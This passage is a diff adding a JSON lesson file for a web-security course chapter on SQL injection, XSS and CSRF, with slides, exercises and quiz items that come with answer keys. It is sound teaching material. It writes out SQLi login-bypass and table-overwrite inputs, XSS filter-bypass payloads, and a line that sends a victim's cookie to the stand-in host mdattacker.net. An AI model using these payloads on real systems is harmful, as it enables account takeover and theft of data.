@@ -1,0 +1,506 @@
+{
+  "course": "SEC3205",
+  "chapter": 8,
+  "title": "Input-Based Vulnerabilities (SQLi, XSS & CSRF)",
+  "short": "SQLi, XSS & CSRF",
+  "minutes": 40,
+  "source": "Lecture 8 (Dr. Ahmed Bukhari, 42 slides) · WAHH Ch 9, 12, 13",
+  "big": "Three classic web attacks share one root cause—<b>trusting input the app should not</b>. {sqli|<b>SQL injection</b>} attacks the database by mixing user data into interpreted SQL queries (fix: {paramq|prepared statements} + allow-listing). {xss|<b>Cross-site scripting (XSS)</b>} attacks other users by smuggling script into the app's trusted origin past the {sop|Same-Origin Policy} (fix: validate + context-aware encoding). {csrf|<b>CSRF</b>} tricks a logged-in browser into sending a forged request with its auto-attached cookie (fix: unpredictable anti-CSRF token + <code>SameSite</code>).",
+  "map": [
+    ["sqli", "is prevented directly by", "paramq"],
+    ["xss", "bypasses protection of", "sop"],
+    ["reflectedxss", "delivers script in one request unlike", "storedxss"],
+    ["domxss", "never appears in the server reply unlike", "reflectedxss"],
+    ["csrf", "abuses auto-attached cookies, stopped by", "csrftoken"],
+    ["storedxss", "can chain together with", "csrf"]
+  ],
+  "sections": [
+    {
+      "id": "s1",
+      "part": {
+        "label": "Part 1",
+        "title": "SQL Injection (WAHH Ch 9)",
+        "intro": "Why interpreted query languages break open when user input mixes with programmer instructions."
+      },
+      "title": "Interpreted Contexts & Attacking Data Stores",
+      "html": "<p>Data stores—<b>SQL databases, XML repositories, and LDAP directories</b>—hold user accounts, permissions, and configuration. Because apps usually connect at <b>one privilege level</b> for everyone, subverting the app ↔ store conversation lets an attacker step right past app-layer access controls.</p><table><thead><tr><th>Language kind</th><th>Examples</th><th>How it runs</th></tr></thead><tbody><tr><td><b>Interpreted</b></td><td>SQL, PHP, Perl, LDAP</td><td>A runtime reads instructions line by line as it runs</td></tr><tr><td><b>Compiled</b></td><td>C, C++</td><td>Turned into machine instructions ahead of time for the CPU</td></tr></tbody></table><div class=\"flow\"><b>Why injection happens:</b> Programmer's instructions + User-supplied data → Interpreter runs the mix!</div><p>When crafted input carries syntax with special meaning in the language, it <b>breaks out of the data context</b> and runs as <b>program instructions</b>. The exact same breakout idea works in SQL, LDAP, XPath, or message queues.</p>",
+      "cue": {
+        "q": "Why does code injection happen in interpreted languages like SQL?",
+        "a": "Because the interpreter mixes programmer instructions with user-supplied data and executes them together—so crafted syntax breaks out of the data context and runs as commands."
+      },
+      "check": {
+        "type": "mc",
+        "question": "Why can interfering with the app-to-database query bypass application-layer access controls?",
+        "answer": "Apps usually query the DB through one shared privilege level",
+        "wrong": [
+          { "text": "Databases ignore every WHERE clause automatically over HTTPS", "why": "HTTPS encrypts transit and does not disable SQL WHERE filtering." },
+          { "text": "SQL is compiled into CPU machine code directly inside the user's browser", "why": "SQL is an interpreted query language executed by the database server." },
+          { "text": "XML and LDAP never accept query languages from web servers", "why": "XML (XPath) and LDAP are common interpreted data-store targets too." }
+        ],
+        "hints": ["Recall the Attacking Data Stores slide—how many DB privilege levels does an app normally use?"],
+        "explanation": "Because web apps typically access the database with one shared privilege level, subverting the query lets an attacker bypass app-layer permission checks."
+      }
+    },
+    {
+      "id": "s2",
+      "title": "SQLi Mechanics: Stray Quote Probe, OR 1=1 & Login Bypass",
+      "html": "<p>Consider a book search running: <code>SELECT author,title,year FROM books WHERE publisher = 'Wiley' AND published=1</code>. Those <b>single quotes</b> around <code>'Wiley'</code> are the only wall separating data from SQL code.</p><ul><li><b>The warning sign (stray quote):</b> Searching for <code>O'Reilly</code> builds <code>publisher = 'O'Reilly'</code> → the DB throws <code>Incorrect syntax near 'Reilly'</code> (Unclosed quotation mark). Submitting a single quote (<code>'</code>) is the classic probe proving input reaches SQL unescaped!</li><li><b>Returning every record:</b> Entering <code>Wiley' OR 1=1--</code> turns the query into <code>... WHERE publisher = 'Wiley' OR 1=1--' and published=1</code>. <code>OR 1=1</code> is always true, and <code>--</code> comments out the trailing quote and <code>published=1</code> filter—exposing unpublished books too! <i>(MySQL note: use <code>-- </code> with a space, or <code>#</code>.)</i></li><li><b>Bypassing a login:</b> On <code>SELECT * FROM users WHERE username = 'marcus' AND password = 'secret'</code>, typing <code>admin'--</code> as username (any password) runs <code>SELECT * FROM users WHERE username = 'admin'</code>—dropping the password check completely! No username? <code>' OR 1=1--</code> returns all users, and the first is usually admin.</li></ul>",
+      "cue": {
+        "q": "What does a SQL syntax error from submitting a single quote (') tell you—and what does admin'-- do in a login query?",
+        "a": "A quote error proves user input reaches SQL unescaped (you can close the string and inject SQL). admin'-- closes the username string and comments out the entire password check, logging you in as admin."
+      },
+      "check": {
+        "type": "mc",
+        "question": "In the book search query, what do the two dashes (--) do in Wiley' OR 1=1--?",
+        "answer": "They comment out the trailing quote and the rest of the filter",
+        "wrong": [
+          { "text": "They encrypt the publisher name inside the database response", "why": "Dashes are SQL comment syntax, not encryption." },
+          { "text": "They subtract 1 from every book's publication year", "why": "In SQL, -- starts a comment until the end of the line." },
+          { "text": "They force the browser to switch from GET to POST automatically", "why": "SQL comments are parsed by the DB server, never the browser." }
+        ],
+        "hints": ["Think about what SQL ignores after -- (or # in MySQL)."],
+        "explanation": "The -- sequence tells the database to ignore everything after it—eliminating the dangling quote and any remaining AND filter. (MySQL needs a space after -- or #.)"
+      }
+    },
+    {
+      "id": "s3",
+      "title": "All SQL Verbs, Finding SQLi & Sanitizing SQLi",
+      "html": "<p>{sqli|SQL injection} lives in <b>every SQL verb</b>—not just <code>SELECT</code>. Remotely, you infer the verb from what the feature does (search = <code>SELECT</code>, sign-up = <code>INSERT</code>, change password = <code>UPDATE</code>, empty basket = <code>DELETE</code>).</p><ul><li><b><code>SELECT</code> (softest target):</b> Usually ends in <code>WHERE</code>, so truncating with <code>--</code> cleanly leaves valid SQL. Occasionally appears in <code>ORDER BY</code> or table/column names.</li><li><b><code>INSERT</code>:</b> Must match the VALUES count and types (e.g., <code>foo', 'bar', 9999, 0)--</code> lets an attacker pick their own ID and admin <code>privs = 0</code>!).</li><li><b><code>UPDATE</code>:</b> <code>admin' or 1=1--</code> produces <code>WHERE user = 'admin' OR 1=1</code>—overwriting <b>every user's password</b>!</li><li><b><code>DELETE</code> &amp; safe testing:</b> A broken <code>WHERE</code> wipes an entire table. <b>Always get written consent and take a full database backup before probing live apps</b> (even logins can trigger hidden UPDATEs).</li></ul><p><b>Finding SQLi:</b> Probe <b>every input—both parameter name and value</b>: URL parameters, cookies, POST data (including hidden fields), and HTTP headers (<code>User-Agent</code>, <code>Referer</code>).</p><table><thead><tr><th>Where SQLi happens</th><th>Attack input</th><th>How to sanitize</th></tr></thead><tbody><tr><td>String in <code>WHERE</code></td><td><code>' OR 1=1--</code></td><td>{paramq|Prepared statement}: <code>bind_param(&quot;s&quot;, $u)</code></td></tr><tr><td><code>INSERT</code> VALUES</td><td><code>foo', 'bar', 9999, 0)--</code></td><td>Prepared statement for every field: <code>VALUES (?,?,?,?)</code></td></tr><tr><td><code>UPDATE / DELETE</code></td><td><code>admin' or 1=1--</code></td><td>Prepared statement + always scope <code>WHERE</code></td></tr><tr><td>Numeric, unquoted</td><td><code>2 OR 1=1</code></td><td>Prepared statement or cast: <code>$id = (int)$_GET['id'];</code></td></tr><tr><td>Structure (<code>ORDER BY</code>, table/column)</td><td><code>ORDER BY &lt;input&gt;</code></td><td><b>Cannot bind names</b> → <b>allow-list</b>: <code>in_array($col, ['title','year','price'])</code></td></tr></tbody></table>",
+      "cue": {
+        "q": "Why can't prepared statements fix ORDER BY <input>, and what should you do instead?",
+        "a": "Prepared statements can only bind data values—never SQL structure like column or table names. Validate structural choices against a strict allow-list (e.g., in_array($col, ['title','year','price']))."
+      },
+      "extras": [
+        {
+          "kind": "example",
+          "label": "SQLi Walkthrough",
+          "title": "Trace the INSERT privilege-escalation attack",
+          "problem": "Self-registration runs <code>INSERT INTO users (username, password, ID, privs) VALUES ('&lt;u&gt;', 'secret', 2248, 1)</code>. Show what happens when the username is <code>foo', 'bar', 9999, 0)--</code>.",
+          "answer": "The query injects attacker-chosen ID 9999 and privs 0, commenting out the real password, ID, and default privs 1.",
+          "steps": [
+            { "ask": "What query does the DB receive?", "do": "<code>VALUES ('foo', 'bar', 9999, 0)--', 'secret', 2248, 1)</code>", "why": "The attacker closes the username quote and supplies all remaining column values." },
+            { "ask": "What gets ignored?", "do": "<code>', 'secret', 2248, 1)</code> after <code>--</code>", "why": "The comment removes the programmer's hardcoded ID and low-privilege value 1." },
+            { "ask": "Why is the catch important?", "do": "The injected <code>VALUES</code> list must still match column count and data types", "why": "Otherwise the database throws a syntax/column-count error instead of inserting." },
+            { "ask": "How do you fix it?", "do": "Use <code>VALUES (?, ?, ?, ?)</code> with bound parameters", "why": "The attacker's string becomes a literal username, never extra columns." }
+          ]
+        }
+      ],
+      "check": {
+        "type": "mc",
+        "question": "Which defense stops SQL injection inside a dynamic ORDER BY clause where user input picks the sort column?",
+        "answer": "Check the column name against an allow-list",
+        "wrong": [
+          { "text": "Bind the column name using bind_param(&quot;s&quot;, $col) inside ORDER BY ?", "why": "Prepared-statement placeholders bind literal values, not column or table names." },
+          { "text": "Strip spaces and uppercase the SQL keywords once", "why": "Naive blacklists are easily bypassed." },
+          { "text": "Switch the form from GET to POST over HTTPS", "why": "POST and HTTPS never prevent SQL injection." }
+        ],
+        "hints": ["Remember the one exception on the Sanitizing SQL Injection table."],
+        "explanation": "You can't bind structural names like table or column identifiers—allow-list them explicitly."
+      }
+    },
+    {
+      "id": "s4",
+      "part": {
+        "label": "Part 2",
+        "title": "Cross-Site Scripting — XSS (WAHH Ch 12)",
+        "intro": "Attacking the users instead of the server—and why the Same-Origin Policy is what makes XSS so valuable."
+      },
+      "title": "Why Attackers Target Users, 3 Myths & Same-Origin Policy",
+      "html": "<p>With {xss|<b>Cross-Site Scripting (XSS)</b>}, the bug still lives in the server app—yet the primary target is <b>another user</b>, not the database. One flaw × millions of users beats hacking a fortified bank server: <i>why break into a bank when you can compromise 1% of its 10 million customers?</i></p><p>An injected script can hijack sessions, perform actions as the victim, steal personal data, log keystrokes, or run commands on their machine.</p><table><thead><tr><th>✗ Myth</th><th>✓ Reality</th></tr></thead><tbody><tr><td><i>&quot;Users get hit only if they're careless.&quot;</i></td><td>Stored XSS hits even the most careful user with <b>no interaction</b></td></tr><tr><td><i>&quot;XSS is a lame, low-impact bug.&quot;</i></td><td>It is the <b>#1 web threat</b> and can become a self-propagating worm</td></tr><tr><td><i>&quot;You can't own an app via XSS.&quot;</i></td><td>Chained skillfully (e.g., hitting an admin), XSS leads to <b>complete compromise</b></td></tr></tbody></table><p><b>Why go through the app? The {sop|Same-Origin Policy (SOP)}:</b> Browsers only let JavaScript read cookies belonging to the <b>domain that issued them</b>. Running <code>document.cookie</code> on <code>attacker.net</code> reads only attacker cookies—worthless! XSS smuggles the attacker's script <b>inside the victim's trusted origin</b> (e.g., <code>mdsec.net</code>), so the browser gladly hands over the session cookie.</p>",
+      "cue": {
+        "q": "Why doesn't an attacker just host document.cookie on attacker.net instead of exploiting XSS?",
+        "a": "Because of the Same-Origin Policy: scripts can only read cookies belonging to the domain they run from. XSS smuggles the script into the victim's trusted origin so it can access the real session cookie."
+      },
+      "check": {
+        "type": "mc",
+        "question": "Why does the Same-Origin Policy explain the power of Cross-Site Scripting (XSS)?",
+        "answer": "Only scripts in the issuing origin can read cookies, and XSS runs there",
+        "wrong": [
+          { "text": "The Same-Origin Policy blocks HTTPS from encrypting cookies on banking sites", "why": "HTTPS encrypts transit; SOP restricts cross-origin browser access." },
+          { "text": "The Same-Origin Policy forces SQL queries to execute inside client HTML", "why": "SQL runs on the server, completely separate from browser SOP." },
+          { "text": "The Same-Origin Policy automatically removes all &lt;script&gt; tags from POST requests", "why": "SOP isolates origins; it does not sanitize reflected or stored input." }
+        ],
+        "hints": ["Compare document.cookie running on mdattacker.net vs reflected by mdsec.net."],
+        "explanation": "XSS matters because it executes attacker JavaScript inside the vulnerable site's own origin—letting it bypass cross-origin isolation and read that origin's data/cookies."
+      }
+    },
+    {
+      "id": "s5",
+      "title": "The Three Varieties of XSS: Reflected, Stored & DOM-Based",
+      "html": "<table><thead><tr><th>Variety</th><th>Also called</th><th>How it reaches the victim</th><th>Key trait</th></tr></thead><tbody><tr><td><b>{reflectedxss|Reflected}</b></td><td>First-order</td><td>Echoed straight from request into response (e.g., <code>?message=&lt;script&gt;...</code>)</td><td>~75% of real-world XSS; 1 request → 1 response; must lure victim to link</td></tr><tr><td><b>{storedxss|Stored}</b></td><td>Second-order</td><td>Saved (e.g., in DB/auction question) and served later to other users</td><td><b>Most dangerous</b> — post once, wait; no lure needed; hits active/admin users</td></tr><tr><td><b>{domxss|DOM-based}</b></td><td>Client-side</td><td>Page's own JS reads URL (<code>document.location</code>) and writes to DOM (<code>document.write</code>)</td><td><b>Never in server's HTTP response</b> — server sends static HTML to everyone</td></tr></tbody></table><p><b>Real payload (not just a pop-up!):</b> <code>var i = new Image; i.src = &quot;http://mdattacker.net/&quot; + document.cookie;</code> silently ships the victim's session token to the attacker. Worse, with a persistent <b>&quot;remember me&quot;</b> cookie, the victim doesn't even need to be actively logged in!</p><p><i>Fun note:</i> Stored XSS has no real &quot;cross-site&quot; element—the name is a slight misnomer that stuck anyway.</p>",
+      "cue": {
+        "q": "Which XSS variety never appears in the server's HTTP response, and which is usually most dangerous?",
+        "a": "DOM-based XSS never appears in the server's reply (the page's own JS copies from URL into the DOM). Stored XSS is usually most dangerous because one post hits every visitor (including logged-in admins) without luring anyone."
+      },
+      "extras": [
+        {
+          "kind": "bug",
+          "title": "Spot the DOM-based XSS sink",
+          "intro": "Click the JavaScript line that writes attacker-controlled URL data directly as HTML/script.",
+          "lang": "javascript",
+          "lines": [
+            "var url = document.location;",
+            "var pos = url.indexOf('message=') + 8;",
+            "var message = url.substring(pos);",
+            "document.write(message);"
+          ],
+          "bug": 3,
+          "hint": "Which line outputs raw untrusted text into the DOM so &lt;script&gt; executes?",
+          "why": "document.write(message) interprets untrusted URL data as raw HTML—executing &lt;script&gt; payloads purely client-side without the server ever seeing them!",
+          "fix": [
+            "var params = new URLSearchParams(location.search);",
+            "var message = params.get('message') || '';",
+            "document.getElementById('msg').textContent = message;"
+          ],
+          "fixWhy": "Assigning to textContent treats input strictly as plain text—never executable HTML or JavaScript."
+        }
+      ],
+      "check": {
+        "type": "mc",
+        "question": "Why is Stored XSS usually considered MORE dangerous than Reflected XSS?",
+        "answer": "It sits in the app and fires automatically for every visitor, even admins",
+        "wrong": [
+          { "text": "Stored XSS only happens inside static CSS stylesheets on offline machines", "why": "Stored XSS lives in saved app data like comments, reviews, or forum posts." },
+          { "text": "Reflected XSS cannot execute JavaScript inside modern browsers at all", "why": "Reflected XSS executes JavaScript in the victim's origin once they open the crafted URL." },
+          { "text": "Stored XSS automatically disables HTTPS certificates on the entire internet", "why": "XSS runs inside the browser origin, not TLS certificate authorities." }
+        ],
+        "hints": ["Compare luring a victim to click a link vs posting once and waiting."],
+        "explanation": "Stored XSS needs no phishing link: anyone who visits the affected page (including active users and admins) runs the script immediately."
+      }
+    },
+    {
+      "id": "s6",
+      "title": "Finding XSS, Bypassing Weak Filters & Preventing XSS",
+      "html": "<p><b>Finding XSS (5-step repeatable method):</b> (1) Plant a unique harmless marker like <code>myxsstestdmqlwp</code> in every parameter; (2) Watch for unmodified reflections in responses; (3) Test <b>every vector</b> (URL, POST body, cookies, <code>Referer</code>, <code>User-Agent</code>); (4) Read the exact landing context (HTML text, tag attribute, script, URL); (5) Break out and prove with a harmless pop-up.</p><p><b>Why blacklist filters lose:</b> Apps often try stripping <code>&lt;script&gt;</code> once—easy to defeat:</p><ul><li><b>Change case:</b> <code>&lt;ScRiPt&gt;alert(1)&lt;/ScRiPt&gt;</code></li><li><b>Add stray spaces:</b> <code>&lt;script &gt;alert(1)&lt;/script &gt;</code></li><li><b>Nest the tag:</b> <code>&lt;scr&lt;script&gt;ipt&gt;alert(1)...</code> (strip once → valid tag!)</li><li><b>Encode / null-byte:</b> <code>%00&lt;script&gt;</code> or <code>&amp;#x3c;script&amp;#x3e;</code></li><li><b>Skip <code>&lt;script&gt;</code> entirely:</b> <code>&lt;img src=x onerror=alert(1)&gt;</code> (event handlers need no <code>&lt;script&gt;</code>!)</li></ul><table><thead><tr><th>Where XSS happens</th><th>Prevention</th><th>Example</th></tr></thead><tbody><tr><td>Reflected / Stored in HTML</td><td>Validate + <b>HTML-encode output</b></td><td><code>htmlspecialchars($x)</code></td></tr><tr><td>Tag attribute / JS string</td><td>Context-aware encoding; escape quotes/backslashes</td><td><code>&quot;</code> → <code>&amp;quot;</code></td></tr><tr><td>User-supplied HTML (rich comments)</td><td><b>Whitelist of safe tags</b> via trusted library</td><td>OWASP AntiSamy</td></tr><tr><td>DOM-based XSS</td><td>Use <b>safe DOM sinks</b> in JS</td><td><code>el.textContent = x</code> (not <code>innerHTML</code>)</td></tr></tbody></table>",
+      "cue": {
+        "q": "Why doesn't stripping <script> stop XSS—and what is the difference between fixing HTML output vs DOM-based XSS?",
+        "a": "Event handlers like <img src=x onerror=alert(1)>, mixed case, nesting (<scr<script>ipt>), and encodings bypass tag stripping. Fix HTML output with context-aware encoding (htmlspecialchars) and DOM XSS with safe sinks (el.textContent instead of innerHTML)."
+      },
+      "extras": [
+        {
+          "kind": "order",
+          "title": "Order the 5-step XSS detection method",
+          "intro": "Arrange the repeatable steps for finding XSS across an application.",
+          "result": "Plant marker → watch reflections → test every vector → read context → break out &amp; prove.",
+          "steps": [
+            "Plant a unique harmless marker string (e.g., myxsstestdmqlwp)",
+            "Search responses to see where the marker comes back unmodified",
+            "Test every input vector (URL, POST, cookies, HTTP headers)",
+            "Inspect the exact landing context (HTML body, attribute, script, URL)",
+            "Craft a context-specific payload and verify with a harmless pop-up"
+          ]
+        }
+      ],
+      "check": {
+        "type": "mc",
+        "question": "A developer strips the exact lowercase word &lt;script&gt; once from comments. Which payload immediately bypasses it?",
+        "answer": "&lt;img src=x onerror=alert(1)&gt;",
+        "wrong": [
+          { "text": "Using el.textContent = comment on the client side", "why": "textContent is a safe defense against XSS, not a bypass payload." },
+          { "text": "Applying OWASP AntiSamy with a strict whitelist", "why": "AntiSamy is a trusted HTML sanitizer defense." },
+          { "text": "Binding the comment using a SQL prepared statement", "why": "Prepared statements stop SQLi, not HTML/JS execution in the browser." }
+        ],
+        "hints": ["Event handlers execute JavaScript without any <script> tag at all."],
+        "explanation": "Blacklist stripping fails because attackers can change case, nest tags, encode characters, or trigger JS via event handlers like onerror."
+      }
+    },
+    {
+      "id": "s7",
+      "part": {
+        "label": "Part 3",
+        "title": "CSRF & Chained Attacks (WAHH Ch 13)",
+        "intro": "Forging requests from a victim's own browser—and recognizing how real attacks chain together."
+      },
+      "title": "Cross-Site Request Forgery (CSRF) & Name That Attack",
+      "html": "<p>In {csrf|<b>CSRF (Cross-Site Request Forgery)</b>}, the attacker <b>never needs to steal the session cookie</b>. Because the browser <b>auto-attaches cookies</b> to every request for a site—even one triggered from another tab or email—a trap page can silently submit a bank transfer as the logged-in victim!</p><p>An endpoint is vulnerable when it relies <b>only on cookies</b> and has predictable parameters. <b>How to stop CSRF:</b></p><ul><li><b>{csrftoken|Anti-CSRF token} (main defense):</b> An unpredictable, per-session secret token required on every state-changing request—rejected if missing or wrong.</li><li><b><code>SameSite</code> cookies (modern built-in):</b> <code>SameSite=Lax</code> or <code>Strict</code> tells the browser not to attach the cookie on cross-site requests.</li><li><b>Re-authenticate (defense in depth):</b> Require password/confirm/CAPTCHA on high-value actions.</li><li><i>Weak on its own:</i> Checking the <code>Referer</code> header can be missing or spoofed—use it only as a secondary check.</li></ul><div class=\"note\"><b>Chaining matters:</b> Stored XSS running inside an admin's browser can read or bypass anti-CSRF tokens and forge an admin request—combining <b>Stored XSS + CSRF</b>!</div>",
+      "cue": {
+        "q": "Why doesn't CSRF need to steal the session cookie, and what is the primary defense?",
+        "a": "Because browsers automatically attach the session cookie to requests sent to that site—even from a malicious tab. Primary defense: an unpredictable, per-session anti-CSRF token (backed by SameSite cookies and re-auth)."
+      },
+      "extras": [
+        {
+          "kind": "sort",
+          "title": "Class Activity — Name That Attack",
+          "intro": "Classify all 5 scenarios from Dr. Bukhari's Lecture 8 activity!",
+          "bins": ["SQL Injection", "Stored XSS", "Reflected XSS", "CSRF", "Stored XSS + CSRF"],
+          "items": [
+            { "t": "1. Typing admin'-- in a login username logs you in as admin", "bin": 0, "why": "Closes the SQL string and comments out the password check." },
+            { "t": "2. A forum comment silently sends every future viewer's cookie to an attacker", "bin": 1, "why": "Saved in the app and runs for every later viewer." },
+            { "t": "3. Clicking an emailed link runs a script reflected on the shop's error page", "bin": 2, "why": "Single request/response—victim must be lured to the link." },
+            { "t": "4. Visiting a 'You won a prize!' tab triggers a transfer on your logged-in bank", "bin": 3, "why": "Browser auto-attached the bank cookie to a forged cross-site request." },
+            { "t": "5. A product review script runs when admin opens reviews and creates a new admin", "bin": 4, "why": "Stored XSS executes in admin's browser and chains into CSRF account creation." }
+          ]
+        }
+      ],
+      "check": {
+        "type": "mc",
+        "question": "How do you test whether a state-changing request is vulnerable to CSRF?",
+        "answer": "Replay the request cross-origin without the CSRF token",
+        "wrong": [
+          { "text": "Submit a single quote (') into the search bar and watch for SQL syntax errors", "why": "That tests for SQL injection, not CSRF." },
+          { "text": "Plant myxsstestdmqlwp and inspect if it reflects unescaped in HTML", "why": "That is the marker test for XSS, not CSRF." },
+          { "text": "Subtract two consecutive Base64 session tokens in hex", "why": "That tests session token predictability (Burp Sequencer)." }
+        ],
+        "hints": ["Recall the 'How to test for it' box on the CSRF summary slide."],
+        "explanation": "If a state-changing request succeeds without a unique unpredictable token (relying only on auto-attached cookies), it is vulnerable to CSRF."
+      }
+    }
+  ],
+  "sheet": "Everything from Lecture 8 on one page: SQLi across all verbs, Reflected/Stored/DOM XSS, SOP, and CSRF.",
+  "rules": [
+    { "t": "One Root Cause", "h": "<div class=\"note\"><b>SQLi</b> = attacks DB · <b>XSS</b> = attacks users · <b>CSRF</b> = forges user's requests. All three trust input they shouldn't.</div>" },
+    { "t": "Classic SQLi Probes", "h": "<div class=\"eq\">' &nbsp;·&nbsp; Wiley' OR 1=1-- &nbsp;·&nbsp; admin'-- &nbsp;(MySQL: -- space or #)</div>" },
+    { "t": "Stop SQLi", "h": "<div class=\"note\">Bind values with <b>prepared statements</b> (<code>?</code>) · Cast unquoted ints · <b>Allow-list</b> table/column names (<code>ORDER BY</code>).</div>" },
+    { "t": "3 XSS Types", "h": "<div class=\"note\"><b>Reflected</b> (1 req, ~75%) · <b>Stored</b> (saved, worst) · <b>DOM-based</b> (client JS only, never in server reply).</div>" },
+    { "t": "Stop XSS", "h": "<div class=\"note\">HTML-encode output (<code>htmlspecialchars</code>) · Escape attributes/JS · Safe HTML whitelist (AntiSamy) · Safe DOM sink (<code>textContent</code>).</div>" },
+    { "t": "Stop CSRF", "h": "<div class=\"note\">Unpredictable per-session <b>anti-CSRF token</b> + <code>SameSite=Lax/Strict</code> + re-authenticate sensitive actions.</div>" },
+    { "t": "Testing Safety", "h": "<div class=\"note\">Always get written consent and a full DB backup before probing UPDATE/DELETE—and test only authorized systems.</div>" }
+  ],
+  "quiz": [
+    {
+      "id": "q1",
+      "type": "mc",
+      "question": "What happens when a book search builds SQL with string concatenation and a user searches for O'Reilly?",
+      "answer": "The stray quote breaks the SQL string — a classic SQLi sign",
+      "wrong": [
+        { "text": "The database automatically escapes the quote and returns a safe JSON object", "why": "String concatenation provides no automatic escaping." },
+        { "text": "The browser deletes the user's session cookie immediately", "why": "A DB syntax error does not wipe client cookies." },
+        { "text": "The server converts SQL into compiled C++ machine code", "why": "SQL remains interpreted regardless of quotes." }
+      ],
+      "hints": ["Think about why the single quote is the tell-tale probe."],
+      "explanation": "Unescaped quotes break SQL string boundaries, causing syntax errors like 'Unclosed quotation mark'—proving input reaches SQL raw."
+    },
+    {
+      "id": "q2",
+      "type": "mc",
+      "question": "Which MySQL detail must you remember when commenting out the rest of a SQL query?",
+      "answer": "MySQL requires a space after -- (or use # comment syntax)",
+      "wrong": [
+        { "text": "MySQL ignores quotes completely inside WHERE clauses", "why": "MySQL parses quotes normally in SQL strings." },
+        { "text": "MySQL only supports C-style /* ... */ without any single-line comments", "why": "MySQL supports both -- (with trailing space) and # comments." },
+        { "text": "MySQL forbids commenting out password checks in SELECT queries", "why": "Comment syntax works identically in SELECT statements." }
+      ],
+      "hints": ["Check the small MySQL note bar on the Returning Every Record slide."],
+      "explanation": "In MySQL, -- starts a comment only when followed by whitespace (or a control char); # also starts a line comment."
+    },
+    {
+      "id": "q3",
+      "type": "mc",
+      "question": "Why is SELECT usually considered the &quot;softest&quot; SQL injection target?",
+      "answer": "Its WHERE clause sits at the end, so -- keeps SQL valid syntax",
+      "wrong": [
+        { "text": "SELECT queries never accept user input inside web applications", "why": "Search boxes, logins, and profiles routinely pass user input to SELECT." },
+        { "text": "INSERT, UPDATE, and DELETE are completely immune to SQL injection", "why": "All four SQL verbs are vulnerable when built via string concatenation." },
+        { "text": "SELECT runs strictly inside browser CSS without hitting the DB", "why": "SELECT runs on the database server." }
+      ],
+      "hints": ["Compare WHERE at the end of SELECT vs matching VALUES count in INSERT."],
+      "explanation": "Because WHERE normally sits at the end of SELECT, appending -- drops the rest cleanly without breaking syntax."
+    },
+    {
+      "id": "q4",
+      "type": "mc",
+      "question": "What happens if an attacker supplies admin' or 1=1-- to an UPDATE password-change query?",
+      "answer": "Because 1=1 is always true, every row gets overwritten",
+      "wrong": [
+        { "text": "Only the attacker's own browser history is cleared", "why": "The UPDATE runs across every matching row in the DB table." },
+        { "text": "Nothing changes because UPDATE never reads WHERE clauses", "why": "UPDATE uses WHERE to decide which rows to modify." },
+        { "text": "The database safely rolls back automatically without errors", "why": "The query is valid SQL and executes cleanly against all rows." }
+      ],
+      "hints": ["Remember the red warning box on the UPDATE slide."],
+      "explanation": "OR 1=1 makes WHERE match every row—potentially modifying every account in the table."
+    },
+    {
+      "id": "q5",
+      "type": "mc",
+      "question": "Before probing UPDATE or DELETE endpoints on a live authorized app, what two precautions are required?",
+      "answer": "Written consent from the owner plus a full DB backup",
+      "wrong": [
+        { "text": "Disable HTTPS and clear all audit logs beforehand", "why": "Never disable security controls or wipe audit logs." },
+        { "text": "Remove the WHERE clause first to test faster", "why": "Removing WHERE destroys entire tables." },
+        { "text": "Email all users their plaintext passwords for safety", "why": "Passwords must never be stored or emailed in plaintext." }
+      ],
+      "hints": ["Look at the yellow Ethics/Before testing bar on UPDATE and DELETE slides."],
+      "explanation": "Probing UPDATE/DELETE can modify or wipe real data, so always obtain written consent and a full DB backup first."
+    },
+    {
+      "id": "q6",
+      "type": "mc",
+      "question": "When testing an app for SQL injection, which parts of a request must you probe?",
+      "answer": "Names and values in URLs, cookies, POST, headers",
+      "wrong": [
+        { "text": "Only visible text boxes on the login form", "why": "Hidden fields, cookies, headers, and parameter names also reach SQL." },
+        { "text": "Only the HTML page title inside the &lt;head&gt; tag", "why": "Page titles are output, not request inputs." },
+        { "text": "Only numeric query parameters inside GET URLs", "why": "Strings, POST fields, cookies, and headers are just as injectable." }
+      ],
+      "hints": ["Remember the red warning box on Finding SQL Injection Bugs."],
+      "explanation": "Test every input vector—URL params, cookies, POST fields (including hidden ones), and headers like Referer/User-Agent—both names and values."
+    },
+    {
+      "id": "q7",
+      "type": "mc",
+      "question": "Why is XSS sometimes called the &quot;Godfather&quot; of attacks on users?",
+      "answer": "It is the most common web flaw and scales across users",
+      "wrong": [
+        { "text": "It only affects mainframe computers running compiled C++", "why": "XSS targets web browsers of ordinary users across the web." },
+        { "text": "It requires physical access to the bank's locked server room", "why": "XSS exploits a flaw in the web app remotely over HTTP." },
+        { "text": "It only works if the user writes custom SQL inside DevTools", "why": "Victims simply visit a vulnerable page or link." }
+      ],
+      "hints": ["Think about compromising 1% of 10 million customers."],
+      "explanation": "XSS is the most prevalent web vulnerability and yields massive payoff by targeting millions of end users through a single trusted app."
+    },
+    {
+      "id": "q8",
+      "type": "mc",
+      "question": "Roughly what share of real-world XSS bugs are Reflected (&quot;first-order&quot;) XSS?",
+      "answer": "About 75%",
+      "wrong": [
+        { "text": "About 5%", "why": "Reflected XSS is by far the most common variety, not rare." },
+        { "text": "About 15%", "why": "The lecture specifically cites ≈75%." },
+        { "text": "About 100%", "why": "Stored and DOM-based XSS also account for major real-world flaws." }
+      ],
+      "hints": ["Check the bottom line of the Reflected card on Three Varieties of XSS."],
+      "explanation": "Reflected (first-order) XSS accounts for roughly 75% of real-world XSS findings."
+    },
+    {
+      "id": "q9",
+      "type": "mc",
+      "question": "How does a persistent &quot;remember me&quot; cookie make Reflected XSS even worse?",
+      "answer": "The stored cookie still re-authenticates the victim",
+      "wrong": [
+        { "text": "It automatically turns Reflected XSS into SQL UNION injection", "why": "XSS and SQLi remain distinct vulnerability classes." },
+        { "text": "It prevents browsers from enforcing the Same-Origin Policy", "why": "SOP stays active; the persistent cookie simply means the victim is always signed in." },
+        { "text": "It forces document.cookie to ignore HttpOnly automatically", "why": "Remember-me doesn't bypass HttpOnly—it just keeps the session valid without a prior login step." }
+      ],
+      "hints": ["Look at step 1 ('User logs in') of the XSS hijack flow."],
+      "explanation": "With a persistent remember-me cookie, step 1 isn't needed—the victim auto-authenticates as soon as they click the crafted link."
+    },
+    {
+      "id": "q10",
+      "type": "mc",
+      "question": "Which XSS variety is delivered when the server returns the exact SAME static HTML to everyone, yet client-side JavaScript copies a URL parameter into document.write()?",
+      "answer": "DOM-based XSS",
+      "wrong": [
+        { "text": "Reflected XSS", "why": "Reflected XSS echoes the attacker's payload directly inside the server's HTTP response." },
